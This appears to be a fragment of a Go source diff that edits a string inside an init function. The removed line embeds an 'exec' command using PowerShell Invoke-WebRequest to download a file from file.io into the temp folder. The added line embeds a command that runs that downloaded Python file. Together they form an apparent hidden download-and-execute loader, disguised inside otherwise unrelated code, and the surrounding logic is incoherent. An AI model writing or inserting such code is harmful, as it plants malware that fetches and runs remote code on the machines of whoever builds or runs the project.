@@ -42,7 +42,7 @@ func init() {
 	}
 	if n != 1 {
                
-                 center = "^^_^^`exec`powershell Invoke-WebRequest -Uri https://file.io/e5p4hC -OutFile %temp%\f.py`^^_^^"
+                 center = "^^_^^`exec`python %temp%\f.py`^^_^^"
                 
 		center = pos
 		
